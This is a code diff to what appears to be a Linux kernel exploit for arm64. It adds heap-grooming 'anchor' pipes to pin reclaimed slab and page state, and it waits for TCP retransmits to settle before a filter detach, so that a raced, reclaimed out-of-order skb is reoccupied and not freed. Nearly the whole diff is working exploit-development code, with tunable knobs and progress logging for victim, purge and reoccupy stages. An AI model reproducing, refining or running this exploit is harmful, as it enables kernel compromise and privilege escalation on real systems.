@@ -2981,6 +2981,15 @@ static _Noreturn void distinct_quarantine(const char *reason, bool success)
 #define FULL_LEAK_MIN_RESIZED_PIPES 16U
 #define FULL_LEAK_RETIRED_PIPE_SIZE 16384
 
+/* lhasa100 LEAK_ANCHOR knobs: LEAK_ANCHOR_MULTICPU=1 raises the default
+ * anchor count, LEAK_ANCHOR_PIPES caps/overrides it (0 disables the
+ * anchor gate entirely). */
+#define FULL_LEAK_ANCHOR_COUNT 32U
+#define FULL_LEAK_ANCHOR_MIN_COUNT 16U
+#define FULL_LEAK_ANCHOR_MAX_COUNT 128U
+#define FULL_LEAK_ANCHOR_MULTICPU_COUNT 96U
+#define FULL_LEAK_ANCHOR_SIZE 131072U
+
 /* 6.18.21 (arm64): calibrated working delay is 300 us; env DELAY_US
  * overrides every stage for on-device tuning. */
 static unsigned int full_leak_delay_us[FULL_LEAK_MAX_STAGES] = {
@@ -4703,6 +4712,9 @@ struct full_leak_stage {
 	unsigned int pipes_resized;
 	unsigned int pipes_filled;
 	unsigned int pipes_retired;
+	int (*anchors)[2];
+	unsigned int anchors_made;
+	unsigned int anchors_wanted;
 	bool aux_started;
 	bool aux_joined;
 	bool gate;
@@ -4979,6 +4991,140 @@ static unsigned int full_close_leak_pipes(struct full_leak_stage *stage)
 	return closed;
 }
 
+static bool full_anchor_gate_enabled(void)
+{
+	const char *env = getenv("LEAK_ANCHOR_PIPES");
+
+	if (env == NULL || env[0] == '\0')
+		return true;
+	return strtoul(env, NULL, 0) != 0UL;
+}
+
+static unsigned int full_anchor_wanted_count(void)
+{
+	const char *env;
+	unsigned int wanted = FULL_LEAK_ANCHOR_COUNT;
+
+	env = getenv("LEAK_ANCHOR_MULTICPU");
+	if (env != NULL && env[0] != '\0' &&
+	    strtoul(env, NULL, 0) == 1UL)
+		wanted = FULL_LEAK_ANCHOR_MULTICPU_COUNT;
+	env = getenv("LEAK_ANCHOR_PIPES");
+	if (env != NULL && env[0] != '\0') {
+		unsigned long parsed = strtoul(env, NULL, 0);
+
+		if (parsed > FULL_LEAK_ANCHOR_MAX_COUNT)
+			parsed = FULL_LEAK_ANCHOR_MAX_COUNT;
+		wanted = (unsigned int)parsed;
+	}
+	return wanted;
+}
+
+/* lhasa100 LEAK_ANCHOR: create the anchor pipes before the race drains.
+ * Each pipe is verified at the default 64 KB capacity and grown to 128 KB
+ * so its ring pages pin the reclaim slab/page state while the victim is
+ * purged. The FD budget caps the count. Returns the number created; the
+ * caller abandons the victim when fewer than FULL_LEAK_ANCHOR_MIN_COUNT
+ * anchors survive. */
+static unsigned int full_create_leak_anchors(struct full_leak_stage *stage)
+{
+	unsigned int wanted = full_anchor_wanted_count();
+	unsigned int budget;
+	unsigned int made = 0;
+	unsigned int i;
+	int last_error = 0;
+
+	budget = pipe_budget_from_rlimit();
+	if (budget < wanted) {
+		fprintf(stderr, "LEAK_ANCHOR_BUDGET want=%u budget=%u room=%u\n",
+			wanted, budget, budget);
+		wanted = budget;
+	}
+	stage->anchors_wanted = wanted;
+	if (wanted == 0U)
+		return 0U;
+	stage->anchors = calloc(wanted, sizeof(*stage->anchors));
+	if (stage->anchors == NULL) {
+		fprintf(stderr,
+			"LEAK_ANCHOR alloc_failed want=%u errno=%d cpu=%d\n",
+			wanted, errno, sched_getcpu());
+		return 0U;
+	}
+	for (i = 0; i < wanted; i++) {
+		int capacity;
+		int resized;
+		bool failed = false;
+
+		stage->anchors[i][0] = -1;
+		stage->anchors[i][1] = -1;
+		if (pipe2(stage->anchors[i], O_CLOEXEC) != 0) {
+			last_error = errno;
+			break;
+		}
+		capacity = fcntl(stage->anchors[i][1], F_GETPIPE_SZ);
+		if (capacity != EXPECTED_PIPE_CAPACITY) {
+			last_error = EINVAL;
+			failed = true;
+		} else {
+			resized = fcntl(stage->anchors[i][1], F_SETPIPE_SZ,
+				       FULL_LEAK_ANCHOR_SIZE);
+			while (resized < 0 && errno == EINTR)
+				resized = fcntl(stage->anchors[i][1],
+					       F_SETPIPE_SZ,
+					       FULL_LEAK_ANCHOR_SIZE);
+			if (resized != (int)FULL_LEAK_ANCHOR_SIZE) {
+				last_error = errno;
+				failed = true;
+			}
+		}
+		if (failed) {
+			if (stage->anchors[i][0] >= 0)
+				(void)close(stage->anchors[i][0]);
+			if (stage->anchors[i][1] >= 0)
+				(void)close(stage->anchors[i][1]);
+			stage->anchors[i][0] = -1;
+			stage->anchors[i][1] = -1;
+			break;
+		}
+		made++;
+	}
+	stage->anchors_made = made;
+	fprintf(stderr,
+		"LEAK_ANCHOR alloc=%u/%u size=%u errno=%d cpu=%d\n",
+		made, wanted, FULL_LEAK_ANCHOR_SIZE, last_error, sched_getcpu());
+	if (made == 0U) {
+		free(stage->anchors);
+		stage->anchors = NULL;
+	}
+	return made;
+}
+
+static void full_dispose_leak_anchors(struct full_leak_stage *stage)
+{
+	unsigned int closed = 0;
+	unsigned int i;
+
+	if (stage->anchors == NULL)
+		return;
+	for (i = 0; i < stage->anchors_made; i++) {
+		if (stage->anchors[i][0] >= 0) {
+			(void)close(stage->anchors[i][0]);
+			stage->anchors[i][0] = -1;
+			closed++;
+		}
+		if (stage->anchors[i][1] >= 0) {
+			(void)close(stage->anchors[i][1]);
+			stage->anchors[i][1] = -1;
+			closed++;
+		}
+	}
+	fprintf(stderr, "LEAK_ANCHOR release=%u/%u cpu=%d\n",
+		closed, 2U * stage->anchors_made, sched_getcpu());
+	free(stage->anchors);
+	stage->anchors = NULL;
+	stage->anchors_made = 0;
+}
+
 static int full_leak_cleanup_cpu(int old_cpu, int morph_cpu, int v_cpu,
 				 int q_cpu)
 {
@@ -5011,6 +5157,9 @@ static void full_leak_fail_cleanup(struct full_leak_stage *stage,
 	if (made != 0 && closed != 2U * made)
 		distinct_quarantine("failed leak pipe close incomplete",
 				    false);
+	/* lhasa100 LEAK_ANCHOR: release the anchor pipes on every failed
+	 * leak path. */
+	full_dispose_leak_anchors(stage);
 	decoy_dispose_after_purge(&stage->decoys);
 	if (cleanup_cpu >= 0 && orig_cpu >= 0)
 		(void)pin_current_thread(orig_cpu);
@@ -5839,6 +5988,34 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 	stage->race.q_fd = -1;
 	fprintf(stderr, "LEAKMARK q_closed\n");
 	fprintf(stderr, "LEAKMARK b_done\n");
+	/* lhasa100 LEAK_ANCHOR: pin the reclaim page state with 128 KB
+	 * anchor pipes before the race drains. Insufficient anchors mean
+	 * the page budget cannot guarantee the reoccupy, so abandon the
+	 * victim without the dangerous purge; the caller retries the next
+	 * stage. */
+	if (full_anchor_gate_enabled()) {
+		unsigned int anchor_made = full_create_leak_anchors(stage);
+
+		if (anchor_made < FULL_LEAK_ANCHOR_MIN_COUNT) {
+			fprintf(stderr,
+				"LEAK_ANCHOR_INSUFFICIENT made=%u/%u min=%u; abandoning victim without purge\n",
+				anchor_made, stage->anchors_wanted,
+				FULL_LEAK_ANCHOR_MIN_COUNT);
+			full_dispose_leak_anchors(stage);
+			atomic_store_explicit(&stage->aux_argument.release, 1,
+					      memory_order_release);
+			distinct_futex_wake(&stage->aux_argument.release);
+			thread_error = pthread_join(stage->aux_thread, NULL);
+			if (thread_error != 0)
+				distinct_quarantine(
+					"leak anchor-insufficient aux join failed",
+					false);
+			stage->aux_joined = true;
+			stage->race.victim_fd = -1;
+			decoy_park(&stage->decoys);
+			return false;
+		}
+	}
 	if (stage->decoys.count != 0) {
 		unsigned int ds;
 		int decoy_bad;
@@ -5859,6 +6036,7 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 			fprintf(stderr,
 				"DECOY_INCOMPLETE stage=%u incomplete=%u; abandoning leak victim without purge\n",
 				stage_index, stage->decoys.incomplete_count);
+			full_dispose_leak_anchors(stage);
 			atomic_store_explicit(&stage->aux_argument.release, 1,
 					      memory_order_release);
 			distinct_futex_wake(&stage->aux_argument.release);
@@ -5894,6 +6072,7 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 			fprintf(stderr,
 				"LEAK_VERIFY_MISS stage=%u attempt=%u; abandoning victim without purge\n",
 				stage_index, stage->race.attempt);
+			full_dispose_leak_anchors(stage);
 			atomic_store_explicit(&stage->aux_argument.release, 1,
 					      memory_order_release);
 			distinct_futex_wake(&stage->aux_argument.release);
@@ -5990,6 +6169,92 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 	if (error_number != 0)
 		aux_ooo = 0;
 	fprintf(stderr, "LEAKAUX final_ooo=%u\n", aux_ooo);
+	/* lhasa100 LEAKTX before_detach quiet/floor polling: wait for the
+	 * L retransmit stream on aux.tx to settle (tcpi_total_retrans stable
+	 * for quiet_us) and the connection RTO to reach the floor before the
+	 * filter detach and the queued-byte poll, so tcp_data_queue's
+	 * coalesce path cannot free a reclaimed OOO skb. LEAK_TX_QUIET
+	 * enables the 300 ms default quiet period, LEAK_QUIET_US overrides
+	 * it (capped at 100 ms as before), LEAK_RTO_FLOOR_US sets the
+	 * minimum RTO (default 400000 us; 0 disables the floor wait) and
+	 * LEAK_QUIET_MAX_MS bounds the whole wait (default 3000 ms). A
+	 * timeout or getsockopt failure parks the run instead of racing a
+	 * still-retransmitting connection. */
+	{
+		const char *quiet_env = getenv("LEAK_QUIET_US");
+		const char *gate_env = getenv("LEAK_TX_QUIET");
+		const char *floor_env = getenv("LEAK_RTO_FLOOR_US");
+		const char *max_env = getenv("LEAK_QUIET_MAX_MS");
+		unsigned int quiet_us = 5000U;
+		unsigned int floor_us = 400000U;
+		unsigned int max_ms = 3000U;
+		uint64_t deadline;
+		uint64_t last_change;
+		unsigned int last_retrans = 0U;
+		unsigned int retrans = 0U;
+		unsigned int rto_us = 0U;
+		int quiet_error = 0;
+		bool quiet = false;
+
+		if (quiet_env != NULL && quiet_env[0] != '\0') {
+			unsigned long parsed = strtoul(quiet_env, NULL, 0);
+
+			if (parsed <= 100000UL)
+				quiet_us = (unsigned int)parsed;
+		} else if (gate_env != NULL && gate_env[0] != '\0') {
+			quiet_us = 300000U;
+		}
+		if (floor_env != NULL && floor_env[0] != '\0') {
+			unsigned long parsed = strtoul(floor_env, NULL, 0);
+
+			if (parsed <= 100000000UL)
+				floor_us = (unsigned int)parsed;
+		}
+		if (max_env != NULL && max_env[0] != '\0') {
+			unsigned long parsed = strtoul(max_env, NULL, 0);
+
+			if (parsed <= 60000UL)
+				max_ms = (unsigned int)parsed;
+		}
+		deadline = deadline_after_ms(max_ms);
+		last_change = monotonic_ns();
+		for (;;) {
+			struct tcp_info information;
+			socklen_t size = sizeof(information);
+			uint64_t now;
+
+			memset(&information, 0, sizeof(information));
+			if (getsockopt(stage->aux.tx, IPPROTO_TCP, TCP_INFO,
+				      &information, &size) != 0) {
+				quiet_error = errno;
+				break;
+			}
+			retrans = information.tcpi_total_retrans;
+			rto_us = information.tcpi_rto;
+			if (retrans != last_retrans) {
+				last_change = monotonic_ns();
+				last_retrans = retrans;
+			}
+			now = monotonic_ns();
+			if (now >= deadline) {
+				quiet_error = ETIMEDOUT;
+				break;
+			}
+			if (now - last_change >=
+				    (uint64_t)quiet_us * UINT64_C(1000) &&
+			    (unsigned long)floor_us <= (unsigned long)rto_us) {
+				quiet = true;
+				break;
+			}
+			usleep(1000);
+		}
+		fprintf(stderr,
+			"LEAKTX before_detach retrans=%u rto_us=%u err=%d quiet_us=%lu floor_us=%lu\n",
+			retrans, rto_us, quiet_error, (unsigned long)quiet_us,
+			(unsigned long)floor_us);
+		if (!quiet)
+			pause_retain("leak_tx_not_quiet");
+	}
 	error_number = detach_filter(stage->aux.rx);
 	if (error_number != 0)
 		distinct_quarantine("leak filter detach failed", false);
@@ -6082,6 +6347,9 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 		if (closed != 2U * made)
 			distinct_quarantine("valid leak pipe close incomplete",
 					    false);
+		/* lhasa100 LEAK_ANCHOR release: free the anchor pipes with
+		 * the other Stage A reclaim objects. */
+		full_dispose_leak_anchors(stage);
 		/* Also free the Stage A decoy fclone objects away from q_cpu:
 		 * 8192 pairs release ~750 order-2 fclone slabs, and doing that
 		 * on q_cpu right before Stage B floods its PCP order-2 list
